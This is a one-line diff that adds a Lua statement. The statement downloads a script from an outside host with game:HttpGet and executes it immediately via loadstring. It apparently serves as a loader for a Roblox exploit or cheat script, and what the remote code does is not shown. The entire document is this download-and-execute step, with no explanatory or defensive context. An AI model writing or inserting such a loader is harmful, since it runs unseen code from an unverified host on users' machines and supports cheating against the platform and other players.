@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("http://redyn.my/Red/Loader/dd1e111961.lua"))()
